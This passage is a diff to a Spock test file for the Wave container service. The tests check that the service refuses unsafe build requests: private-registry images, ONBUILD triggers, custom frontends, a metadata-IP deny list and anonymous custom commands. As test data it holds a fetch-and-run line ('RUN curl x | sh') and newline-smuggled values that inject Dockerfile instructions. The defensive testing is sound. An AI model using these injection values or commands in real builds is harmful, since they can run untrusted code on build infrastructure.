@@ -24,6 +24,7 @@ import spock.lang.Unroll
 import java.time.Instant
 import java.time.temporal.ChronoUnit
 
+import groovy.json.JsonOutput
 import io.micronaut.context.ApplicationContext
 import io.micronaut.context.annotation.Property
 import io.micronaut.http.HttpRequest
@@ -33,6 +34,7 @@ import io.micronaut.http.client.annotation.Client
 import io.micronaut.http.server.util.HttpClientAddressResolver
 import io.micronaut.test.annotation.MockBean
 import io.micronaut.test.extensions.spock.annotation.MicronautTest
+import io.seqera.wave.api.BuildContext
 import io.seqera.wave.api.BuildTemplate
 import io.seqera.wave.api.ContainerConfig
 import io.seqera.wave.api.ContainerLayer
@@ -43,6 +45,8 @@ import io.seqera.wave.api.ScanMode
 import io.seqera.wave.api.SubmitContainerTokenRequest
 import io.seqera.wave.api.SubmitContainerTokenResponse
 import io.seqera.wave.config.CondaOpts
+import io.seqera.wave.config.CranOpts
+import io.seqera.wave.config.PixiOpts
 import io.seqera.wave.api.Visibility
 import io.seqera.wave.configuration.BuildConfig
 import io.seqera.wave.exception.HttpResponseException
@@ -57,6 +61,8 @@ import io.seqera.wave.service.soci.SociPushService
 import io.seqera.wave.core.ContainerPlatform
 import io.seqera.wave.core.RegistryProxyService
 import io.seqera.wave.exception.BadRequestException
+import io.seqera.wave.core.spec.ContainerSpec
+import io.seqera.wave.core.spec.ConfigSpec
 import io.seqera.wave.exchange.DescribeWaveContainerResponse
 import io.seqera.wave.service.builder.BuildFormat
 import io.seqera.wave.service.builder.BuildRequest
@@ -288,6 +294,75 @@ class ContainerControllerTest extends Specification {
 
     String decode(String str) {
         new String(str.decodeBase64())
+    }
+
+    def 'should reject a base image with onbuild triggers' () {
+        given:
+        def inspect = Mock(ContainerInspectServiceImpl)
+        def controller = new ContainerController(inspectService: inspect)
+        def identity = new PlatformId(new User(id: 100))
+        def spec = { List<String> triggers -> new ContainerSpec(null, null, null, null, null, ConfigSpec.parse(JsonOutput.toJson([config: [OnBuild: triggers]])), null) }
+        def build = { String file, String platform, BuildFormat format=BuildFormat.DOCKER ->
+            BuildRequest.of(containerFile: file, platform: ContainerPlatform.of(platform), format: format, identity: identity) }
+
+        when: 'no trigger'
+        controller.checkBaseImageTriggers(build('FROM alpine\nRUN ls\n', 'linux/amd64'))
+        then:
+        1 * inspect.containerSpec('alpine', 'linux/amd64', identity) >> spec(null)
+        noExceptionThrown()
+
+        when: 'a trigger in the base image'
+        controller.checkBaseImageTriggers(build('FROM ubuntu AS b\nFROM acme/base\n', 'linux/amd64'))
+        then:
+        1 * inspect.containerSpec('ubuntu', 'linux/amd64', identity) >> spec([])
+        1 * inspect.containerSpec('acme/base', 'linux/amd64', identity) >> spec(['COPY --from=private.cr.seqera.io/wave/build:x / /'])
+        def e = thrown(BadRequestException)
+        e.message.contains('acme/base')
+
+        when: 'every platform of a multi-platform build is checked'
+        controller.checkBaseImageTriggers(build('FROM acme/base\n', 'linux/amd64,linux/arm64'))
+        then:
+        1 * inspect.containerSpec('acme/base', 'linux/amd64', identity) >> spec([])
+        1 * inspect.containerSpec('acme/base', 'linux/arm64', identity) >> spec(['RUN ls'])
+        thrown(BadRequestException)
+
+        when: 'the platform of the --platform flag'
+        controller.checkBaseImageTriggers(build('FROM --platform=linux/arm64 acme/base\n', 'linux/amd64'))
+        then:
+        1 * inspect.containerSpec('acme/base', 'linux/arm64', identity) >> spec(['RUN ls'])
+        0 * inspect.containerSpec('acme/base', 'linux/amd64', _)
+        thrown(BadRequestException)
+
+        when: 'a --platform flag set from the target platform, in a multi-platform build'
+        controller.checkBaseImageTriggers(build('FROM --platform=$TARGETPLATFORM acme/base\n', 'linux/amd64,linux/arm64'))
+        then:
+        1 * inspect.containerSpec('acme/base', 'linux/amd64', identity) >> spec([])
+        1 * inspect.containerSpec('acme/base', 'linux/arm64', identity) >> spec(['RUN ls'])
+        thrown(BadRequestException)
+
+        when: 'a fixed --platform flag is checked once in a multi-platform build'
+        controller.checkBaseImageTriggers(build('FROM --platform=linux/amd64 acme/base\n', 'linux/amd64,linux/arm64'))
+        then:
+        1 * inspect.containerSpec('acme/base', 'linux/amd64', identity) >> spec([])
+        noExceptionThrown()
+
+        when: 'a --platform flag that cannot be read'
+        controller.checkBaseImageTriggers(build('FROM --platform=${FOO%x} acme/base\n', 'linux/amd64'))
+        then:
+        0 * inspect.containerSpec(*_)
+        thrown(BadRequestException)
+
+        when: 'a config that cannot be read'
+        controller.checkBaseImageTriggers(build('FROM acme/base\n', 'linux/amd64'))
+        then:
+        1 * inspect.containerSpec('acme/base', 'linux/amd64', identity) >> { throw new IllegalStateException('boom') }
+        thrown(BadRequestException)
+
+        when: 'a singularity build'
+        controller.checkBaseImageTriggers(build('Bootstrap: docker\nFrom: acme/base\n', 'linux/amd64', BuildFormat.SINGULARITY))
+        then:
+        0 * inspect.containerSpec(*_)
+        noExceptionThrown()
     }
 
     def 'should make a build request' () {
@@ -705,6 +780,17 @@ class ContainerControllerTest extends Specification {
         noExceptionThrown()
 
         when:
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(packages: new PackagesSpec(type: PackagesSpec.Type.CONDA, environment: 'a' * (4 * 1024 * 1024))))
+        then:
+        noExceptionThrown()
+
+        when:
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(packages: new PackagesSpec(type: PackagesSpec.Type.CONDA, environment: 'a' * (4 * 1024 * 1024 + 1))))
+        then:
+        err = thrown(BadRequestException)
+        err.message == 'Attribute `packages.environment` size exceeds the maximum allowed size of 4194304 bytes'
+
+        when:
         controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'foo:latest', towerAccessToken: '123'))
         then:
         noExceptionThrown()
@@ -726,6 +812,199 @@ class ContainerControllerTest extends Specification {
         err = thrown(BadRequestException)
         err.message == "Invalid container image name — offending value: 'http:docker.io/foo:latest'"
 
+        when:
+        validation.@buildConfig = new BuildConfig(defaultBuildRepository: 'private.cr.seqera.io/wave/build', defaultCacheRepository: 'private.cr.seqera.io/wave/cache')
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'private.cr.seqera.io/seqera/platform:latest'))
+        then:
+        err = thrown(BadRequestException)
+        err.message == "Container image not allowed - offending value: 'private.cr.seqera.io/seqera/platform:latest'"
+
+        when: 'a mirror request is checked too'
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'private.cr.seqera.io/seqera/platform:latest', mirror: true, buildRepository: 'quay.io/foo'))
+        then:
+        err = thrown(BadRequestException)
+        err.message == "Container image not allowed - offending value: 'private.cr.seqera.io/seqera/platform:latest'"
+
+        when: 'an image Wave built is not requested by name'
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'private.cr.seqera.io/wave/build:abc123'))
+        then:
+        err = thrown(BadRequestException)
+        err.message == "Container image not allowed - offending value: 'private.cr.seqera.io/wave/build:abc123'"
+
+        when: 'an image of the public repository is'
+        validation.@buildConfig = new BuildConfig(defaultBuildRepository: 'private.cr.seqera.io/wave/build', defaultCacheRepository: 'private.cr.seqera.io/wave/cache', defaultPublicRepository: 'community.wave.seqera.io/library')
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'community.wave.seqera.io/library/samtools:1.21--abc123'))
+        then:
+        noExceptionThrown()
+
+        when: 'nor an image of a denied registry'
+        validation.@denyRegistries = ['private.cr.stage-seqera.io']
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'private.cr.stage-seqera.io/wave/build/stage:abc123'))
+        then:
+        err = thrown(BadRequestException)
+        err.message == "Container image not allowed - offending value: 'private.cr.stage-seqera.io/wave/build/stage:abc123'"
+    }
+
+    @Unroll
+    def 'should reject a request that builds on an image of Wave own registries: #DESC' () {
+        given:
+        def validation = new ValidationServiceImpl()
+        validation.@buildConfig = new BuildConfig(
+                defaultBuildRepository: 'private.cr.seqera.io/wave/build',
+                defaultCacheRepository: 'private.cr.seqera.io/wave/cache',
+                defaultPublicRepository: 'community.wave.seqera.io/library')
+        validation.@denyRegistries = ['169.254.169.254']
+        def controller = new ContainerController(validationService: validation, pairingService: Mock(PairingService), pairingChannel: Mock(PairingChannel), accessService: Mock(RecordAccessService))
+
+        when:
+        controller.validateContainerRequest(REQUEST)
+        then:
+        def err = thrown(BadRequestException)
+        err.message.contains(OFFENDING)
+
+        where:
+        DESC                | OFFENDING                                         | REQUEST
+        'include'           | 'private.cr.seqera.io/wave/build:abc'             | new SubmitContainerTokenRequest(containerImage: 'ubuntu:24.04', containerIncludes: ['private.cr.seqera.io/wave/build:abc'])
+        'conda base image'  | 'private.cr.seqera.io/wave/build:abc'             | new SubmitContainerTokenRequest(packages: new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['jq'], condaOpts: new CondaOpts(baseImage: 'private.cr.seqera.io/wave/build:abc')))
+        'mamba image'       | 'private.cr.seqera.io/wave/build:abc'             | new SubmitContainerTokenRequest(packages: new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['jq'], condaOpts: new CondaOpts(mambaImage: 'private.cr.seqera.io/wave/build:abc')))
+        'pixi image'        | 'private.cr.seqera.io/wave/cache:abc'             | new SubmitContainerTokenRequest(packages: new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['jq'], pixiOpts: new PixiOpts(pixiImage: 'private.cr.seqera.io/wave/cache:abc')))
+        'R image'           | 'PRIVATE.CR.SEQERA.IO/wave/build:abc'             | new SubmitContainerTokenRequest(packages: new PackagesSpec(type: PackagesSpec.Type.CRAN, entries: ['dplyr'], cranOpts: new CranOpts(rImage: 'PRIVATE.CR.SEQERA.IO/wave/build:abc')))
+        'denied host'       | '169.254.169.254/foo:1'                           | new SubmitContainerTokenRequest(packages: new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['jq'], condaOpts: new CondaOpts(baseImage: '169.254.169.254/foo:1')))
+        'docker:// layer'   | 'docker://private.cr.seqera.io/v2/wave/build/blobs/sha256:' | new SubmitContainerTokenRequest(containerImage: 'ubuntu:24.04', containerConfig: new ContainerConfig(layers: [new ContainerLayer('docker://private.cr.seqera.io/v2/wave/build/blobs/sha256:' + 'a'*64, 'sha256:' + 'a'*64, 10, 'sha256:' + 'b'*64)]))
+        'frozen image'      | 'private.cr.seqera.io/wave/build:abc'             | new SubmitContainerTokenRequest(containerImage: 'private.cr.seqera.io/wave/build:abc', freeze: true, buildRepository: 'quay.io/foo/bar')
+        'build context'     | 'docker://private.cr.seqera.io/v2/wave/build/blobs/sha256:' | new SubmitContainerTokenRequest(containerFile: 'RlJPTSB1YnVudHU=', buildContext: BuildContext.of(new ContainerLayer('docker://private.cr.seqera.io/v2/wave/build/blobs/sha256:' + 'a'*64, 'sha256:' + 'a'*64, 10, 'sha256:' + 'b'*64)))
+        'mirror source'     | 'private.cr.seqera.io/wave/build:abc'             | new SubmitContainerTokenRequest(containerImage: 'private.cr.seqera.io/wave/build:abc', mirror: true, buildRepository: 'quay.io/foo')
+    }
+
+    def 'should reject a container file that reads an image of Wave own registries' () {
+        given:
+        def validation = new ValidationServiceImpl()
+        def buildConfig = new BuildConfig(
+                defaultBuildRepository: 'private.cr.seqera.io/wave/build',
+                defaultCacheRepository: 'private.cr.seqera.io/wave/cache',
+                defaultPublicRepository: 'community.wave.seqera.io/library',
+                buildWorkspace: '/some/wsp')
+        validation.@buildConfig = buildConfig
+        def controller = new ContainerController(validationService: validation, buildConfig: buildConfig, inspectService: Mock(ContainerInspectServiceImpl))
+
+        when:
+        def file = 'ARG BASE=private.cr.seqera.io/wave/build:abc\nFROM $BASE\nRUN echo hi\n'
+        controller.makeBuildRequest(new SubmitContainerTokenRequest(containerFile: file.bytes.encodeBase64().toString()), PlatformId.NULL, null)
+        then:
+        def err = thrown(BadRequestException)
+        err.message.startsWith("Container image 'private.cr.seqera.io/wave/build:abc' is on a registry Wave builds to")
+
+        when: 'a name the scan cannot fully read'
+        file = 'ARG B=private.cr.seqera.io/wave/build:abc\nFROM ${B%:abc}:abc\n'
+        controller.makeBuildRequest(new SubmitContainerTokenRequest(containerFile: file.bytes.encodeBase64().toString()), PlatformId.NULL, null)
+        then:
+        err = thrown(BadRequestException)
+        err.message == "Invalid container image name in container file - offending value: '\${B%:abc}:abc'"
+
+        when: 'a custom frontend'
+        file = '# syntax=docker.io/someone/frontend:1\nFROM alpine\n'
+        controller.makeBuildRequest(new SubmitContainerTokenRequest(containerFile: file.bytes.encodeBase64().toString()), PlatformId.NULL, null)
+        then:
+        err = thrown(BadRequestException)
+        err.message.startsWith("Container file frontend not allowed - offending value: 'docker.io/someone/frontend:1'")
+    }
+
+    def 'should check the container file frontend and images' () {
+        given:
+        def validation = new ValidationServiceImpl()
+        def buildConfig = new BuildConfig(
+                defaultBuildRepository: 'private.cr.seqera.io/wave/build',
+                defaultCacheRepository: 'private.cr.seqera.io/wave/cache',
+                condasplitImage: 'private.cr.seqera.io/wave/condasplit:v5')
+        validation.@buildConfig = buildConfig
+        def controller = new ContainerController(validationService: validation, buildConfig: buildConfig)
+
+        when: 'the BuildKit frontend and the condasplit image of the -fast templates'
+        controller.checkContainerFileImages('# syntax=docker/dockerfile:1.7\nFROM alpine\n', false, 'linux/amd64')
+        controller.checkContainerFileImages('# syntax=private.cr.seqera.io/wave/condasplit:v5\nFROM alpine\nRUN --mount=type=bind,from=private.cr.seqera.io/wave/condasplit:v5,source=/,target=/t ls\n', false, 'linux/amd64')
+        then:
+        noExceptionThrown()
+
+        when:
+        controller.checkContainerFileImages('{"syntax": "docker.io/someone/frontend:1"}', false, 'linux/amd64')
+        then:
+        thrown(BadRequestException)
+
+        when:
+        controller.checkContainerFileImages('Bootstrap: docker\nFrom: {{ BASE }}\n', true, 'linux/amd64')
+        then:
+        thrown(BadRequestException)
+
+        when: 'a custom frontend with arguments'
+        controller.checkContainerFileImages('# syntax=docker.io/someone/frontend:1 --opt x\nFROM alpine\n', false, 'linux/amd64')
+        then:
+        thrown(BadRequestException)
+
+        when: 'a custom frontend after a shebang'
+        controller.checkContainerFileImages('#!/usr/bin/env x\n# syntax=docker.io/someone/frontend:1\nFROM alpine\n', false, 'linux/amd64')
+        then:
+        thrown(BadRequestException)
+
+        when: 'an escape character left in an image name'
+        controller.checkContainerFileImages('# escape=`\nFROM private.cr.seqera.io`/wave/build:x\n', false, 'linux/amd64')
+        then:
+        def err = thrown(BadRequestException)
+        err.message == "Invalid container image name in container file - offending value: 'private.cr.seqera.io`/wave/build:x'"
+
+        when: 'a form feed BuildKit reads as white space in a directive'
+        controller.checkContainerFileImages('#\f syntax=docker.io/someone/frontend:1\nFROM alpine\n', false, 'linux/amd64')
+        then:
+        err = thrown(BadRequestException)
+        err.message == 'Container file not allowed - it contains a control character or a non-ASCII space'
+
+        when: 'a non-breaking space before an instruction'
+        controller.checkContainerFileImages('FROM alpine\n\u00A0FROM private.cr.seqera.io/wave/build:x\n', false, 'linux/amd64')
+        then:
+        thrown(BadRequestException)
+
+        when: 'windows line endings'
+        controller.checkContainerFileImages('FROM alpine\r\nRUN echo hi\r\n', false, 'linux/amd64')
+        then:
+        noExceptionThrown()
+    }
+
+    def 'should allow a request that names or builds on public images' () {
+        given:
+        def validation = new ValidationServiceImpl()
+        validation.@buildConfig = new BuildConfig(
+                defaultBuildRepository: 'private.cr.seqera.io/wave/build',
+                defaultCacheRepository: 'private.cr.seqera.io/wave/cache',
+                defaultPublicRepository: 'community.wave.seqera.io/library')
+        def controller = new ContainerController(validationService: validation, pairingService: Mock(PairingService), pairingChannel: Mock(PairingChannel), accessService: Mock(RecordAccessService))
+
+        when: 'naming an image of the build repository is refused'
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'private.cr.seqera.io/wave/build:abc'))
+        then:
+        thrown(BadRequestException)
+
+        when: 'also when extending it without freeze, e.g. with the Fusion layer'
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'private.cr.seqera.io/wave/build:abc', containerConfig: new ContainerConfig(env: ['FOO=1'], layers: [new ContainerLayer('https://fusionfs.seqera.io/releases/pkg/2/fusion.tar.gz', 'sha256:' + 'a'*64, 10, 'sha256:' + 'b'*64)])))
+        then:
+        thrown(BadRequestException)
+
+        when: 'naming an image of the public repository is allowed'
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'community.wave.seqera.io/library/samtools:1.0'))
+        then:
+        noExceptionThrown()
+
+        when: 'and extending it without freeze, e.g. with the Fusion layer'
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(containerImage: 'community.wave.seqera.io/library/samtools:1.0', containerConfig: new ContainerConfig(env: ['FOO=1'], layers: [new ContainerLayer('https://fusionfs.seqera.io/releases/pkg/2/fusion.tar.gz', 'sha256:' + 'a'*64, 10, 'sha256:' + 'b'*64)])))
+        then:
+        noExceptionThrown()
+
+        when: 'and so is building on the public repository'
+        controller.validateContainerRequest(new SubmitContainerTokenRequest(
+                containerImage: 'community.wave.seqera.io/library/samtools:1.0',
+                containerIncludes: ['community.wave.seqera.io/library/bwa:0.7'],
+                containerConfig: new ContainerConfig(env: ['FOO=1'], layers: [new ContainerLayer('docker://quay.io/v2/foo/bar/blobs/sha256:' + 'a'*64, 'sha256:' + 'a'*64, 10, 'sha256:' + 'b'*64)]),
+                packages: new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['jq'], condaOpts: new CondaOpts(baseImage: 'ubuntu:24.04', mambaImage: 'mambaorg/micromamba:1.5'))))
+        then:
+        noExceptionThrown()
     }
 
     def 'should validate layer size' () {
@@ -1228,6 +1507,248 @@ class ContainerControllerTest extends Specification {
             cached == false
             succeeded == true
         }
+    }
+
+    def 'should reject a custom container file from anonymous users unless enabled' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), allowAnonymous: true, anonymousContainerFile: ENABLED, accessService: Mock(RecordAccessService))
+        // freeze without a custom build repository fails right after the new check,
+        // so that error shows the request got past it
+        def req = new SubmitContainerTokenRequest(containerFile: encode('FROM foo'), freeze: true)
+
+        when:
+        controller.handleRequest(null, req, IDENTITY, V2)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        ENABLED | IDENTITY                               | V2    | ERROR
+        null    | PlatformId.NULL                        | true  | 'Missing user access token - a custom container file requires an authenticated user'
+        false   | PlatformId.NULL                        | true  | 'Missing user access token - a custom container file requires an authenticated user'
+        false   | PlatformId.NULL                        | false | 'Missing user access token - a custom container file requires an authenticated user'
+        true    | PlatformId.NULL                        | true  | 'Attribute `buildRepository` must be specified when using freeze mode [1]'
+        false   | new PlatformId(new User(id: 100))      | true  | 'Attribute `buildRepository` must be specified when using freeze mode [1]'
+        false   | new PlatformId(new User(id: 100))      | false | 'Attribute `buildRepository` must be specified when using freeze mode [1]'
+    }
+
+    def 'should reject package commands from anonymous users unless enabled' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), buildConfig: new BuildConfig(), allowAnonymous: true, anonymousContainerFile: ENABLED, accessService: Mock(RecordAccessService))
+        // freeze without a build repository fails right after the new check,
+        // so that error shows the request got past it
+        def packages = new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['samtools'], condaOpts: new CondaOpts(commands: COMMANDS))
+        def req = new SubmitContainerTokenRequest(packages: packages, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, IDENTITY, true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        ENABLED | COMMANDS              | IDENTITY                          | ERROR
+        false   | ['RUN curl x | sh']   | PlatformId.NULL                   | 'Missing user access token - custom package commands require an authenticated user'
+        true    | ['RUN curl x | sh']   | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | null                  | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | ['RUN curl x | sh']   | new PlatformId(new User(id: 100)) | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+    }
+
+    @Unroll
+    def 'should reject custom tool images from anonymous users unless enabled' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), buildConfig: new BuildConfig(), allowAnonymous: true, anonymousContainerFile: ENABLED, accessService: Mock(RecordAccessService))
+        // freeze without a build repository fails right after the new check,
+        // so that error shows the request got past it
+        def packages = new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ['samtools'], condaOpts: new CondaOpts(mambaImage: IMAGE))
+        def req = new SubmitContainerTokenRequest(packages: packages, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, IDENTITY, true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        ENABLED | IMAGE                   | IDENTITY                          | ERROR
+        false   | 'acme/micromamba:2'     | PlatformId.NULL                   | 'Missing user access token - a custom `packages.condaOpts.mambaImage` requires an authenticated user'
+        true    | 'acme/micromamba:2'     | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | 'acme/micromamba:2'     | new PlatformId(new User(id: 100)) | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | 'mambaorg/micromamba:1' | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+    }
+
+    @Unroll
+    def 'should find a custom tool image: #PACKAGES' () {
+        expect:
+        ContainerController.findCustomToolImage(PACKAGES) == EXPECTED
+
+        where:
+        PACKAGES                                                                                            | EXPECTED
+        null                                                                                                | null
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, condaOpts: new CondaOpts())                         | null
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, condaOpts: new CondaOpts(mambaImage: CondaOpts.DEFAULT_MAMBA_IMAGE_V2)) | null
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, condaOpts: new CondaOpts(mambaImage: 'docker.io/mambaorg/micromamba:1.5.1')) | null
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, condaOpts: new CondaOpts(mambaImage: 'mambaorg/micromamba-evil:1'))  | 'packages.condaOpts.mambaImage'
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, condaOpts: new CondaOpts(mambaImage: 'quay.io/mambaorg/micromamba:2')) | 'packages.condaOpts.mambaImage'
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, condaOpts: new CondaOpts(baseImage: 'acme/base:1'))   | null
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, pixiOpts: new PixiOpts(pixiImage: 'public.cr.seqera.io/wave/pixi:0.50.0')) | null
+        new PackagesSpec(type: PackagesSpec.Type.CONDA, pixiOpts: new PixiOpts(pixiImage: 'acme/pixi:1'))     | 'packages.pixiOpts.pixiImage'
+        new PackagesSpec(type: PackagesSpec.Type.CRAN, cranOpts: new CranOpts(rImage: 'rocker/r-ver:4.3.0'))  | null
+        new PackagesSpec(type: PackagesSpec.Type.CRAN, cranOpts: new CranOpts(rImage: 'rocker/tidyverse:4'))  | 'packages.cranOpts.rImage'
+    }
+
+    def 'should reject pip packages from anonymous users unless enabled' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), buildConfig: new BuildConfig(), allowAnonymous: true, anonymousContainerFile: ENABLED, accessService: Mock(RecordAccessService))
+        // freeze without a build repository fails right after the new check,
+        // so that error shows the request got past it
+        def packages = new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ENTRIES)
+        def req = new SubmitContainerTokenRequest(packages: packages, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, IDENTITY, true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        ENABLED | ENTRIES                   | IDENTITY                          | ERROR
+        false   | ['samtools', 'pip:numpy'] | PlatformId.NULL                   | 'Missing user access token - pip packages require an authenticated user'
+        true    | ['samtools', 'pip:numpy'] | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | ['samtools']              | PlatformId.NULL                   | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+        false   | ['samtools', 'pip:numpy'] | new PlatformId(new User(id: 100)) | 'Attribute `buildRepository` must be specified when using freeze mode [3]'
+    }
+
+    @Unroll
+    def 'should find pip packages in a request: #DESC' () {
+        given:
+        def packages = new PackagesSpec(type: PackagesSpec.Type.CONDA, entries: ENTRIES, environment: ENV ? encode(ENV) : null)
+        def req = new SubmitContainerTokenRequest(packages: packages, buildTemplate: TEMPLATE)
+
+        expect:
+        ContainerController.hasPipPackages(req) == EXPECTED
+
+        where:
+        DESC                    | ENTRIES                           | ENV                                                       | TEMPLATE                              | EXPECTED
+        'conda packages'        | ['samtools', 'bwa']               | null                                                      | null                                  | false
+        'pip entry'             | ['samtools', 'pip:numpy']         | null                                                      | null                                  | true
+        'conda lock url'        | ['https://foo.com/lock.txt']      | null                                                      | null                                  | true
+        'environment'           | null                              | 'dependencies:\n  - samtools\n'                           | null                                  | false
+        'environment with pip'  | null                              | 'dependencies:\n  - pip\n  - pip:\n    - numpy\n'         | null                                  | true
+        'flow style pip'        | null                              | '{dependencies: [pip, {pip: [numpy]}]}'                   | null                                  | true
+        'quoted pip key'        | null                              | 'dependencies:\n  - "pip": [numpy]\n'                     | BuildTemplate.CONDA_PIXI_V1           | true
+        'pixi lock file'        | null                              | 'version: 6\npackages:\n- conda: https://x/a.conda\n'     | BuildTemplate.CONDA_PIXI_V1_LOCK      | false
+        'pixi lock with pypi'   | null                              | 'version: 6\npackages:\n- pypi: https://x/a.tar.gz\n'     | BuildTemplate.CONDA_PIXI_V1_LOCK      | true
+        'pixi lock url'         | ['https://foo.com/pixi.lock']     | null                                                      | BuildTemplate.CONDA_PIXI_V1_LOCK      | true
+        'pixi lock escaped key' | null                              | 'version: 6\npackages:\n- "p\\x79pi": https://x/a.tar.gz\n' | BuildTemplate.CONDA_PIXI_V1_LOCK      | true
+        'pixi lock pypi kind'   | null                              | 'version: 4\npackages:\n- kind: pypi\n  url: https://x\n' | BuildTemplate.CONDA_PIXI_V1_LOCK      | true
+        'pixi lock unreadable'  | null                              | 'packages: [\n'                                           | BuildTemplate.CONDA_PIXI_V1_LOCK      | true
+        'pixi lock url and env' | ['https://foo.com/pixi.lock']     | 'version: 6\npackages:\n- conda: https://x/a.conda\n'     | BuildTemplate.CONDA_PIXI_V1_LOCK      | true
+        'pixi no lock file'     | null                              | null                                                      | BuildTemplate.CONDA_PIXI_V1_LOCK      | false
+    }
+
+    def 'should find pip packages in a legacy conda file' () {
+        expect:
+        ContainerController.hasPipPackages(new SubmitContainerTokenRequest(condaFile: encode('dependencies:\n  - pip:\n    - numpy\n')))
+        !ContainerController.hasPipPackages(new SubmitContainerTokenRequest(condaFile: encode('dependencies:\n  - samtools\n')))
+    }
+
+    def 'should find a pip section in a conda file' () {
+        expect:
+        !ContainerController.hasPipSection('name: foo\n')
+        !ContainerController.hasPipSection('dependencies:\n  - numpy\n')
+        ContainerController.hasPipSection('dependencies:\n  - pip:\n    - numpy\n')
+        and: 'a file that cannot be read as a conda environment'
+        ContainerController.hasPipSection('dependencies: {pip: [numpy]}\n')
+        ContainerController.hasPipSection('- a\n- b\n')
+        ContainerController.hasPipSection('dependencies: [\n')
+        and: 'duplicate keys, which parsers resolve differently'
+        ContainerController.hasPipSection('dependencies:\n  - pip:\n    - numpy\ndependencies:\n  - samtools\n')
+    }
+
+    def 'should reject container config with line breaks' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), allowAnonymous: true, accessService: Mock(RecordAccessService))
+        def req = new SubmitContainerTokenRequest(containerImage: 'ubuntu', containerConfig: CONFIG, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, new PlatformId(new User(id: 100)), true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == ERROR
+
+        where:
+        CONFIG                                                    | ERROR
+        new ContainerConfig(workingDir: '/a\nRUN curl x | sh')    | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(env: ['A=1\rRUN curl x | sh'])        | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(entrypoint: ['sh', '-c\nRUN x'])      | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(cmd: ['x\nRUN x'])                    | 'Attribute `containerConfig` must not contain line breaks'
+        new ContainerConfig(layers: [new ContainerLayer('https://h/l.tgz', 'sha256:abc\nRUN x', 10, 'sha256:' + 'a' * 64)]) | "Attribute `containerConfig.layers` must have digests in the form 'sha256:<64 hex characters>'"
+        new ContainerConfig(layers: [new ContainerLayer('https://h/l.tgz', 'sha256:' + 'a' * 64, 10, 'sha256:xyz')])          | "Attribute `containerConfig.layers` must have digests in the form 'sha256:<64 hex characters>'"
+        new ContainerConfig(workingDir: '/a', env: ['A=1'], layers: [new ContainerLayer('https://h/l.tgz', 'sha256:' + 'a' * 64, 10, 'sha256:' + 'b' * 64)]) | 'Attribute `buildRepository` must be specified when using freeze mode [2]'
+    }
+
+    def 'should not check container config line breaks and layer digests without freeze' () {
+        given:
+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), allowAnonymous: true, accessService: Mock(RecordAccessService))
+        // the config is applied by the augmenter, not written into a container file: the request gets past the checks
+        // and fails later on the conflicting attributes
+        def config = new ContainerConfig(env: ['A=1\nB=2'], layers: [new ContainerLayer('https://h/l.tgz', 'sha256:abc', 10, 'sha256:xyz')])
+        def req = new SubmitContainerTokenRequest(containerImage: 'ubuntu', containerFile: 'FROM ubuntu', containerConfig: config, packages: new PackagesSpec())
+
+        when:
+        controller.handleRequest(null, req, new PlatformId(new User(id: 100)), true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == 'Attribute `containerFile` and `packages` conflicts each other'
+    }
+
+    def 'should reject package values that are not allowed' () {
+        given:
